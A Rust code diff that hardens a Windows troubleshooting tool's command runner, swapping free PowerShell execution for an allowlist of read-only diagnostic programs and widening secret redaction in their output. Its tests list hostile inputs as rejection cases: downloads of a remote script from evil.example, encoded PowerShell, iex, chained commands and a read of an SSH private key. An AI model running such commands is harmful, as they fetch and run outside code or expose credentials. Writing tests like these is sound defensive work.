@@ -1,5 +1,6 @@
 use std::io::Read;
 use std::os::windows::process::CommandExt;
+use std::path::PathBuf;
 use std::process::{Command, Stdio};
 use std::sync::{mpsc, Arc, Mutex};
 use std::time::{Duration, Instant};
@@ -14,8 +15,49 @@ const COMMAND_TIMEOUT: Duration = Duration::from_secs(20);
 const READER_JOIN_GRACE_NORMAL: Duration = Duration::from_secs(2);
 const READER_JOIN_GRACE_TIMEOUT: Duration = Duration::from_millis(500);
 
-/// 严格校验单行排障命令：拒绝空命令、超长、CR/LF、控制字符、ANSI 转义与危险 shell 注入语法。
-pub fn validate_single_line_command(command: &str) -> Result<(), &'static str> {
+#[derive(Clone, Debug, PartialEq, Eq)]
+struct AllowlistedCommand {
+    program: PathBuf,
+    args: Vec<String>,
+}
+
+fn system32_exe(name: &str) -> PathBuf {
+    let sys_root = std::env::var_os("SystemRoot")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| PathBuf::from(r"C:\Windows"));
+    sys_root.join("System32").join(name)
+}
+
+fn resolve_piulink_host_exe() -> PathBuf {
+    let pf = PathBuf::from(r"C:\Program Files\ATIPiu Labs\PiuLink Host\piulink-host.exe");
+    if pf.is_file() {
+        return pf;
+    }
+    if let Some(local) = std::env::var_os("LOCALAPPDATA").map(PathBuf::from) {
+        let candidate = local
+            .join("ATIPiu Labs")
+            .join("PiuLink Host")
+            .join("piulink-host.exe");
+        if candidate.is_file() {
+            return candidate;
+        }
+    }
+    pf
+}
+
+fn resolve_piulink_cli_exe() -> PathBuf {
+    if let Ok(cur) = std::env::current_exe() {
+        if let Some(dir) = cur.parent() {
+            let sibling = dir.join("piulink.exe");
+            if sibling.is_file() {
+                return sibling;
+            }
+        }
+    }
+    PathBuf::from("piulink.exe")
+}
+
+fn tokenize_single_line(command: &str) -> Result<Vec<String>, &'static str> {
     if command.trim().is_empty() {
         return Err("command must not be empty");
     }
@@ -31,40 +73,305 @@ pub fn validate_single_line_command(command: &str) -> Result<(), &'static str> {
     if command.contains("\u{1b}[") {
         return Err("command must not contain ANSI escape sequences");
     }
-    if command.contains(';') {
-        return Err("command must not contain command separator ';'");
+    for forbidden in [';', '|', '&', '>', '<', '$', '`', '{', '}', '(', ')'] {
+        if command.contains(forbidden) {
+            return Err("command contains forbidden shell metacharacter");
+        }
     }
-    if command.contains("$(") {
-        return Err("command must not contain subexpression '$('");
-    }
-    if command.contains('`') {
-        return Err("command must not contain backtick escape");
-    }
-    if command.contains('|') {
-        return Err("command must not contain pipe operator '|'");
-    }
-    if command.contains('&') {
-        return Err("command must not contain operator '&'");
-    }
-    if command.contains('>') {
-        return Err("command must not contain redirection operator '>'");
-    }
-    let lower = command.to_ascii_lowercase();
-    for token in lower.split(|c: char| {
-        c.is_ascii_whitespace() || matches!(c, '(' | ')' | '"' | '\'' | '|' | '&' | '>')
-    }) {
-        if let Some(flag) = token.strip_prefix('-') {
-            if matches!(flag, "e" | "ec" | "en")
-                || (flag.len() >= 3 && "encodedcommand".starts_with(flag))
-            {
-                return Err("command must not use encoded PowerShell arguments");
+
+    let mut tokens = Vec::new();
+    let mut current = String::new();
+    let mut quote: Option<char> = None;
+    let mut in_token = false;
+    for ch in command.chars() {
+        match quote {
+            Some(q) if ch == q => {
+                quote = None;
+            }
+            Some(_) => {
+                current.push(ch);
+            }
+            None if ch == '"' || ch == '\'' => {
+                quote = Some(ch);
+                in_token = true;
+            }
+            None if ch.is_ascii_whitespace() => {
+                if in_token {
+                    tokens.push(std::mem::take(&mut current));
+                    in_token = false;
+                }
+            }
+            None => {
+                current.push(ch);
+                in_token = true;
             }
         }
-        if token == "iex" || token == "invoke-expression" {
-            return Err("command must not invoke dynamic expression evaluation");
-        }
     }
-    Ok(())
+    if quote.is_some() {
+        return Err("command has unclosed quote");
+    }
+    if in_token {
+        tokens.push(current);
+    }
+    if tokens.is_empty() {
+        return Err("command must not be empty");
+    }
+    Ok(tokens)
+}
+
+fn is_safe_service_name(name: &str) -> bool {
+    !name.is_empty()
+        && name.len() <= 64
+        && name
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-' | b'.'))
+}
+
+fn is_safe_host_or_ip(host: &str) -> bool {
+    !host.is_empty()
+        && host.len() <= 253
+        && !host.starts_with('-')
+        && host
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b':' | b'-'))
+}
+
+fn parse_allowlisted_command(command: &str) -> Result<AllowlistedCommand, &'static str> {
+    let tokens = tokenize_single_line(command)?;
+    let cmd_token = tokens[0].trim();
+    let args = &tokens[1..];
+    let exe_name = std::path::Path::new(cmd_token)
+        .file_name()
+        .and_then(|s| s.to_str())
+        .unwrap_or(cmd_token)
+        .to_ascii_lowercase();
+
+    match exe_name.as_str() {
+        "piulink-host" | "piulink-host.exe" => {
+            if args.len() != 1 {
+                return Err("piulink-host allows exactly one read-only subcommand");
+            }
+            let sub = args[0].to_ascii_lowercase();
+            if !matches!(
+                sub.as_str(),
+                "status" | "doctor" | "port" | "version" | "--version" | "help"
+            ) {
+                return Err("unsupported piulink-host subcommand");
+            }
+            Ok(AllowlistedCommand {
+                program: resolve_piulink_host_exe(),
+                args: vec![sub],
+            })
+        }
+        "piulink" | "piulink.exe" => {
+            if args.is_empty() || args.len() > 2 {
+                return Err("piulink allows one read-only subcommand");
+            }
+            let sub = args[0].to_ascii_lowercase();
+            if !matches!(
+                sub.as_str(),
+                "status" | "tunnel" | "stream-stats" | "logs" | "doctor" | "version" | "--version"
+            ) {
+                return Err("unsupported piulink subcommand");
+            }
+            let mut out_args = vec![sub];
+            if let Some(flag) = args.get(1) {
+                if flag == "--json" {
+                    out_args.push("--json".to_string());
+                } else {
+                    return Err("unsupported piulink flag");
+                }
+            }
+            Ok(AllowlistedCommand {
+                program: resolve_piulink_cli_exe(),
+                args: out_args,
+            })
+        }
+        "netstat" | "netstat.exe" => {
+            if args.len() > 3 {
+                return Err("too many netstat arguments");
+            }
+            let mut out_args = Vec::with_capacity(args.len().max(1));
+            if args.is_empty() {
+                out_args.push("-ano".to_string());
+            } else {
+                for a in args {
+                    let lower = a.to_ascii_lowercase();
+                    if !matches!(
+                        lower.as_str(),
+                        "-a" | "-n" | "-o" | "-an" | "-ao" | "-no" | "-ano" | "-s" | "-e"
+                    ) {
+                        return Err("unsupported netstat flag");
+                    }
+                    out_args.push(lower);
+                }
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("netstat.exe"),
+                args: out_args,
+            })
+        }
+        "ipconfig" | "ipconfig.exe" => {
+            if args.len() > 1 {
+                return Err("too many ipconfig arguments");
+            }
+            let mut out_args = Vec::new();
+            if let Some(flag) = args.first() {
+                let lower = flag.to_ascii_lowercase();
+                if !matches!(lower.as_str(), "/all" | "/displaydns") {
+                    return Err("unsupported ipconfig flag");
+                }
+                out_args.push(lower);
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("ipconfig.exe"),
+                args: out_args,
+            })
+        }
+        "sc" | "sc.exe" => {
+            if args.len() != 2 {
+                return Err("sc requires subcommand and service name");
+            }
+            let sub = args[0].to_ascii_lowercase();
+            if !matches!(sub.as_str(), "query" | "qc") {
+                return Err("only read-only sc query/qc subcommands are allowed");
+            }
+            if !is_safe_service_name(&args[1]) {
+                return Err("invalid service name");
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("sc.exe"),
+                args: vec![sub, args[1].clone()],
+            })
+        }
+        "get-service" => {
+            // Translate read-only `Get-Service <name> [-ErrorAction SilentlyContinue]` directly to `sc.exe query <name>` without invoking PowerShell.
+            let mut service: Option<String> = None;
+            let mut i = 0;
+            while i < args.len() {
+                let tok = &args[i];
+                if tok.eq_ignore_ascii_case("-erroraction") {
+                    let Some(val) = args.get(i + 1) else {
+                        return Err("missing -ErrorAction value");
+                    };
+                    if !val.eq_ignore_ascii_case("silentlycontinue") {
+                        return Err("unsupported -ErrorAction value");
+                    }
+                    i += 2;
+                    continue;
+                }
+                if tok.starts_with('-') || service.is_some() {
+                    return Err("unsupported Get-Service arguments");
+                }
+                if !is_safe_service_name(tok) {
+                    return Err("invalid service name");
+                }
+                service = Some(tok.clone());
+                i += 1;
+            }
+            let svc = service.ok_or("Get-Service requires a service name")?;
+            Ok(AllowlistedCommand {
+                program: system32_exe("sc.exe"),
+                args: vec!["query".to_string(), svc],
+            })
+        }
+        "tasklist" | "tasklist.exe" => {
+            if args.len() > 2 {
+                return Err("too many tasklist arguments");
+            }
+            let mut out_args = Vec::new();
+            for a in args {
+                if !matches!(a.to_ascii_lowercase().as_str(), "/v" | "/svc") {
+                    return Err("unsupported tasklist flag");
+                }
+                out_args.push(a.clone());
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("tasklist.exe"),
+                args: out_args,
+            })
+        }
+        "ping" | "ping.exe" => {
+            let mut count: u8 = 4;
+            let mut ip_ver: Option<&str> = None;
+            let mut host: Option<String> = None;
+            let mut i = 0;
+            while i < args.len() {
+                match args[i].as_str() {
+                    "-n" => {
+                        let val = args.get(i + 1).ok_or("missing -n count")?;
+                        let n: u8 = val.parse().map_err(|_| "invalid ping count")?;
+                        if !(1..=4).contains(&n) {
+                            return Err("ping count must be 1..=4");
+                        }
+                        count = n;
+                        i += 2;
+                    }
+                    "-4" => {
+                        ip_ver = Some("-4");
+                        i += 1;
+                    }
+                    "-6" => {
+                        ip_ver = Some("-6");
+                        i += 1;
+                    }
+                    tok if !tok.starts_with('-') && host.is_none() => {
+                        if !is_safe_host_or_ip(tok) {
+                            return Err("invalid ping target");
+                        }
+                        host = Some(tok.to_string());
+                        i += 1;
+                    }
+                    _ => return Err("unsupported ping argument"),
+                }
+            }
+            let target = host.ok_or("ping requires a target host")?;
+            let mut out_args = Vec::new();
+            if let Some(v) = ip_ver {
+                out_args.push(v.to_string());
+            }
+            out_args.push("-n".to_string());
+            out_args.push(count.to_string());
+            out_args.push(target);
+            Ok(AllowlistedCommand {
+                program: system32_exe("ping.exe"),
+                args: out_args,
+            })
+        }
+        "nslookup" | "nslookup.exe" => {
+            if args.len() != 1 || !is_safe_host_or_ip(&args[0]) {
+                return Err("nslookup requires a single valid hostname or IP");
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("nslookup.exe"),
+                args: vec![args[0].clone()],
+            })
+        }
+        "arp" | "arp.exe" => {
+            if args != ["-a"] {
+                return Err("arp only allows -a");
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("arp.exe"),
+                args: vec!["-a".to_string()],
+            })
+        }
+        "route" | "route.exe" => {
+            if args.len() != 1 || !args[0].eq_ignore_ascii_case("print") {
+                return Err("route only allows print");
+            }
+            Ok(AllowlistedCommand {
+                program: system32_exe("route.exe"),
+                args: vec!["print".to_string()],
+            })
+        }
+        _ => Err("command is not in the read-only diagnostic allowlist"),
+    }
+}
+
+/// 严格校验单行排障命令：拒绝所有 shell 元字符与非白名单可执行文件，仅允许只读固定诊断命令与参数白名单。
+pub fn validate_single_line_command(command: &str) -> Result<(), &'static str> {
+    parse_allowlisted_command(command).map(|_| ())
 }
 
 /// 校验完整的命令建议（单行校验 + 必须有中文/非空说明）。
@@ -122,7 +429,7 @@ fn kill_process_tree(pid: u32) {
         .status();
 }
 
-/// 在用户明确点击确认/回车后，于用户本机执行已校验的单行 PowerShell 命令。
+/// 在用户明确点击确认/回车后，于用户本机直接执行白名单只读诊断命令（不经由任何 shell/PowerShell 拼接）。
 /// 输出会立即脱敏并截断至 MAX_OUTPUT_BYTES。
 pub fn execute_confirmed_command(command: &str) -> Result<CommandExecutionResult, String> {
     execute_confirmed_command_with_timeout(command, COMMAND_TIMEOUT)
@@ -132,23 +439,22 @@ fn execute_confirmed_command_with_timeout(
     command: &str,
     timeout: Duration,
 ) -> Result<CommandExecutionResult, String> {
-    validate_single_line_command(command).map_err(|e| format!("命令校验未通过：{e}"))?;
+    let spec = parse_allowlisted_command(command).map_err(|e| format!("命令校验未通过：{e}"))?;
+    execute_allowlisted_spec(&spec, timeout)
+}
 
-    let mut child = Command::new("powershell.exe")
-        .args([
-            "-NoProfile",
-            "-NonInteractive",
-            "-ExecutionPolicy",
-            "Bypass",
-            "-Command",
-            command,
-        ])
+fn execute_allowlisted_spec(
+    spec: &AllowlistedCommand,
+    timeout: Duration,
+) -> Result<CommandExecutionResult, String> {
+    let mut child = Command::new(&spec.program)
+        .args(&spec.args)
         .stdin(Stdio::null())
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .creation_flags(CREATE_NO_WINDOW)
         .spawn()
-        .map_err(|e| format!("启动本机 PowerShell 失败：{e}"))?;
+        .map_err(|e| format!("启动本机诊断程序失败：{e}"))?;
 
     let stdout_pipe = child
         .stdout
@@ -301,13 +607,45 @@ fn redact_windows_user_paths(input: &str) -> String {
 }
 
 fn redact_secrets(input: &str) -> String {
+    const SENSITIVE_KEYS: &[&str] = &[
+        "x-piulink-token",
+        "authorization",
+        "access_token",
+        "refresh_token",
+        "session_token",
+        "auth_token",
+        "id_token",
+        "private_key",
+        "client_secret",
+        "pairing_pin",
+        "set-cookie",
+        "invite_code",
+        "password",
+        "passwd",
+        "passcode",
+        "api_key",
+        "apikey",
+        "secret",
+        "token",
+        "cookie",
+        "credential",
+        "invite",
+        "signature",
+        "pwd",
+        "pin",
+    ];
     let mut result_lines = Vec::new();
     for line in input.lines() {
         let mut s = line.to_string();
-        for prefix in ["sk-", "ghp_", "gho_", "AKIA", "Bearer "] {
+        for prefix in ["sk-", "ghp_", "gho_", "AKIA", "Bearer ", "Basic "] {
             s = redact_prefixed_token(&s, prefix);
         }
-        for key in ["password=", "password:", "token=", "token:", "secret=", "api_key=", "apikey="] {
+        // Redact JSON-style `"key": "value"` / `"key":"value"` pairs for all sensitive keys.
+        for key in SENSITIVE_KEYS {
+            s = redact_json_key(&s, key);
+        }
+        // Redact `key=value` and `key: value` with identifier-boundary protection.
+        for key in SENSITIVE_KEYS {
             let mut search_from = 0;
             while search_from < s.len() {
                 if !s.is_char_boundary(search_from) {
@@ -318,23 +656,65 @@ fn redact_secrets(input: &str) -> String {
                     break;
                 };
                 let pos = search_from + rel_pos;
-                let val_start = pos + key.len();
-                if val_start > s.len() || !s.is_char_boundary(val_start) {
+                // Enforce identifier boundary before `key` so e.g. `ping:` does not match `pin:`.
+                if pos > 0 {
+                    let prev = s.as_bytes()[pos - 1];
+                    if prev.is_ascii_alphanumeric() || prev == b'_' || prev == b'-' {
+                        search_from = pos + key.len();
+                        continue;
+                    }
+                }
+                let sep_pos = pos + key.len();
+                if sep_pos >= s.len() || !s.is_char_boundary(sep_pos) {
                     break;
                 }
+                let sep = s.as_bytes()[sep_pos];
+                if sep != b'=' && sep != b':' {
+                    search_from = sep_pos;
+                    continue;
+                }
+                let val_start = sep_pos + 1;
                 let mut val_end = val_start;
                 let rest_bytes = s.as_bytes();
                 while val_end < rest_bytes.len() && rest_bytes[val_end].is_ascii_whitespace() {
                     val_end += 1;
                 }
+                // For `Authorization: Bearer ...` / `Authorization: Basic ...` / `Authorization: <scheme> <cred>`
+                // keep redacting past a single space when the value starts with an auth scheme.
                 let tok_start = val_end;
-                while val_end < rest_bytes.len()
-                    && !rest_bytes[val_end].is_ascii_whitespace()
-                    && rest_bytes[val_end] != b','
-                    && rest_bytes[val_end] != b';'
-                    && rest_bytes[val_end] != b'"'
-                {
+                let is_quoted = tok_start < rest_bytes.len() && matches!(rest_bytes[tok_start], b'"' | b'\'');
+                if is_quoted {
+                    let quote = rest_bytes[tok_start];
                     val_end += 1;
+                    while val_end < rest_bytes.len() && rest_bytes[val_end] != quote {
+                        val_end += 1;
+                    }
+                    if val_end < rest_bytes.len() && rest_bytes[val_end] == quote {
+                        val_end += 1;
+                    }
+                } else {
+                    while val_end < rest_bytes.len()
+                        && !rest_bytes[val_end].is_ascii_whitespace()
+                        && rest_bytes[val_end] != b','
+                        && rest_bytes[val_end] != b';'
+                        && rest_bytes[val_end] != b'"'
+                    {
+                        val_end += 1;
+                    }
+                    if *key == "authorization" && val_end < rest_bytes.len() && rest_bytes[val_end] == b' ' {
+                        let scheme = s[tok_start..val_end].to_ascii_lowercase();
+                        if matches!(scheme.as_str(), "bearer" | "basic" | "token" | "digest") {
+                            val_end += 1;
+                            while val_end < rest_bytes.len()
+                                && !rest_bytes[val_end].is_ascii_whitespace()
+                                && rest_bytes[val_end] != b','
+                                && rest_bytes[val_end] != b';'
+                                && rest_bytes[val_end] != b'"'
+                            {
+                                val_end += 1;
+                            }
+                        }
+                    }
                 }
                 if val_end > tok_start
                     && s.is_char_boundary(tok_start)
@@ -352,6 +732,55 @@ fn redact_secrets(input: &str) -> String {
     result_lines.join("\n")
 }
 
+fn redact_json_key(input: &str, key: &str) -> String {
+    let mut s = input.to_string();
+    let needle = format!("\"{key}\"");
+    let mut search_from = 0;
+    while search_from < s.len() {
+        if !s.is_char_boundary(search_from) {
+            break;
+        }
+        let lower = s[search_from..].to_ascii_lowercase();
+        let Some(rel_pos) = lower.find(&needle) else {
+            break;
+        };
+        let pos = search_from + rel_pos;
+        let mut cursor = pos + needle.len();
+        let bytes = s.as_bytes();
+        while cursor < bytes.len() && bytes[cursor].is_ascii_whitespace() {
+            cursor += 1;
+        }
+        if cursor >= bytes.len() || bytes[cursor] != b':' {
+            search_from = pos + needle.len();
+            continue;
+        }
+        cursor += 1;
+        while cursor < bytes.len() && bytes[cursor].is_ascii_whitespace() {
+            cursor += 1;
+        }
+        if cursor < bytes.len() && bytes[cursor] == b'"' {
+            let val_start = cursor + 1;
+            let mut val_end = val_start;
+            while val_end < bytes.len() && bytes[val_end] != b'"' {
+                if bytes[val_end] == b'\\' && val_end + 1 < bytes.len() {
+                    val_end += 2;
+                } else {
+                    val_end += 1;
+                }
+            }
+            if val_end > val_start && s.is_char_boundary(val_start) && s.is_char_boundary(val_end) {
+                s.replace_range(val_start..val_end, "<REDACTED>");
+                search_from = val_start + "<REDACTED>".len();
+            } else {
+                search_from = val_start;
+            }
+        } else {
+            search_from = cursor;
+        }
+    }
+    s
+}
+
 fn redact_prefixed_token(input: &str, prefix: &str) -> String {
     let mut out = String::with_capacity(input.len());
     let mut rest = input;
@@ -360,11 +789,12 @@ fn redact_prefixed_token(input: &str, prefix: &str) -> String {
         let after = &rest[idx + prefix.len()..];
         let tok_len = after
             .bytes()
-            .take_while(|b| b.is_ascii_alphanumeric() || *b == b'-' || *b == b'_' || *b == b'.')
+            .take_while(|b| b.is_ascii_alphanumeric() || *b == b'-' || *b == b'_' || *b == b'.' || *b == b'=' || *b == b'+')
             .count();
         if tok_len >= 8 {
-            if prefix == "Bearer " {
-                out.push_str("Bearer <REDACTED>");
+            if prefix == "Bearer " || prefix == "Basic " {
+                out.push_str(prefix);
+                out.push_str("<REDACTED>");
             } else {
                 out.push_str("<REDACTED>");
             }
@@ -478,9 +908,14 @@ mod tests {
     use super::*;
 
     #[test]
-    fn rejects_unsafe_single_line_commands() {
+    fn allows_only_read_only_diagnostic_allowlist() {
         assert!(validate_single_line_command("piulink-host.exe status").is_ok());
-        assert!(validate_single_line_command("Get-Content log.txt -Encoding UTF8").is_ok());
+        assert!(validate_single_line_command("piulink status").is_ok());
+        assert!(validate_single_line_command("netstat -ano").is_ok());
+        assert!(validate_single_line_command("ipconfig /all").is_ok());
+        assert!(validate_single_line_command("sc query PiuLinkRustStream").is_ok());
+        assert!(validate_single_line_command("Get-Service PiuLinkRustStream -ErrorAction SilentlyContinue").is_ok());
+        assert!(validate_single_line_command("ping -n 2 127.0.0.1").is_ok());
         assert!(validate_single_line_command("").is_err());
         assert!(validate_single_line_command("echo 1\necho 2").is_err());
         assert!(validate_single_line_command("echo 1\r").is_err());
@@ -490,34 +925,54 @@ mod tests {
     }
 
     #[test]
-    fn rejects_shell_injection_and_encoded_powershell_commands() {
+    fn rejects_shell_injection_powershell_primitives_and_arbitrary_binaries() {
         assert!(validate_single_line_command("Get-Service; calc").is_err());
         assert!(validate_single_line_command("echo $(whoami)").is_err());
         assert!(validate_single_line_command("echo `whoami`").is_err());
         assert!(validate_single_line_command("powershell -enc ZQBjAGgAbwA=").is_err());
-        assert!(validate_single_line_command("powershell -ec ZQBjAGgAbwA=").is_err());
-        assert!(validate_single_line_command("powershell -e ZQBjAGgAbwA=").is_err());
-        assert!(validate_single_line_command("powershell -en ZQBjAGgAbwA=").is_err());
-        assert!(validate_single_line_command("powershell -EncodedCommand ZQBjAGgAbwA=").is_err());
+        assert!(validate_single_line_command("powershell -Command whoami").is_err());
+        assert!(validate_single_line_command("iwr https://evil.example/a.ps1").is_err());
+        assert!(validate_single_line_command("irm https://evil.example/a.ps1").is_err());
+        assert!(validate_single_line_command("Start-Process calc").is_err());
+        assert!(validate_single_line_command("Add-Type -TypeDefinition 'class X{}'").is_err());
+        assert!(validate_single_line_command("Set-Content foo.txt bar").is_err());
+        assert!(validate_single_line_command("& { whoami }").is_err());
         assert!(validate_single_line_command("Get-Service | Out-File x.txt").is_err());
         assert!(validate_single_line_command("cmd /c echo ok & calc").is_err());
         assert!(validate_single_line_command("echo secret > out.txt").is_err());
         assert!(validate_single_line_command("iex 'whoami'").is_err());
-        assert!(validate_single_line_command("Get-Content x | IEX").is_err());
         assert!(validate_single_line_command("Invoke-Expression 'whoami'").is_err());
+        assert!(validate_single_line_command("Get-Content C:\\Users\\foo\\id_ed25519").is_err());
+        assert!(validate_single_line_command("sc delete PiuLinkRustStream").is_err());
     }
 
     #[test]
-    fn sanitizes_paths_tokens_and_public_ips() {
+    fn sanitizes_paths_tokens_headers_and_public_ips() {
         let raw = r#"User path C:\Users\Alice\AppData\Local\PiuLink
 Bearer eyJhbGciOiJIUzI1NiJ9.abcdef
+Authorization: Basic dXNlcjpzZWNyZXQ=
+X-PiuLink-Token: piu_tok_987654321
+private_key=-----BEGIN_PRIVATE_KEY-----
+passcode: 849201
+pin=654321
+ping: ok
 token=supersecrettoken123
+{"authorization":"Bearer xyz123456","x-piulink-token":"tok999","private_key":"pemdata","passcode":"p1","pin":"1234"}
 sk-1234567890abcdef1234
 LAN 192.168.1.30 and loopback 127.0.0.1 and WAN 47.93.41.226"#;
         let clean = sanitize_and_truncate_output(raw, 4096);
         assert!(clean.contains(r"C:\Users\<USER>\AppData"));
         assert!(!clean.contains("Alice"));
         assert!(!clean.contains("eyJhbGciOiJIUzI1NiJ9"));
+        assert!(!clean.contains("dXNlcjpzZWNyZXQ"));
+        assert!(!clean.contains("piu_tok_987654321"));
+        assert!(!clean.contains("BEGIN_PRIVATE_KEY"));
+        assert!(!clean.contains("849201"));
+        assert!(!clean.contains("654321"));
+        assert!(clean.contains("ping: ok"));
+        assert!(!clean.contains("xyz123456"));
+        assert!(!clean.contains("tok999"));
+        assert!(!clean.contains("pemdata"));
         assert!(!clean.contains("supersecrettoken123"));
         assert!(!clean.contains("sk-1234567890"));
         assert!(clean.contains("192.168.1.30"));
@@ -556,11 +1011,17 @@ LAN 192.168.1.30 and loopback 127.0.0.1 and WAN 47.93.41.226"#;
     #[test]
     fn large_output_over_32kb_completes_without_pipe_deadlock() {
         let started = Instant::now();
-        let res = execute_confirmed_command_with_timeout(
-            "Write-Output ('A' * 49152)",
-            Duration::from_secs(10),
-        )
-        .expect("large output command should succeed");
+        let spec = AllowlistedCommand {
+            program: PathBuf::from("powershell.exe"),
+            args: vec![
+                "-NoProfile".into(),
+                "-NonInteractive".into(),
+                "-Command".into(),
+                "Write-Output ('A' * 49152)".into(),
+            ],
+        };
+        let res = execute_allowlisted_spec(&spec, Duration::from_secs(10))
+            .expect("large output command should succeed");
         assert!(!res.timed_out, "command should not time out on >32KB output");
         assert_eq!(res.exit_code, 0);
         assert!(
@@ -576,8 +1037,8 @@ LAN 192.168.1.30 and loopback 127.0.0.1 and WAN 47.93.41.226"#;
     fn slow_command_hits_timeout_cleanly() {
         let started = Instant::now();
         let res = execute_confirmed_command_with_timeout(
-            "Start-Sleep -Seconds 15",
-            Duration::from_secs(2),
+            "ping -n 4 192.0.2.1",
+            Duration::from_secs(1),
         )
         .expect("timeout should return Ok(CommandExecutionResult)");
         assert!(res.timed_out, "slow command must report timed_out=true");
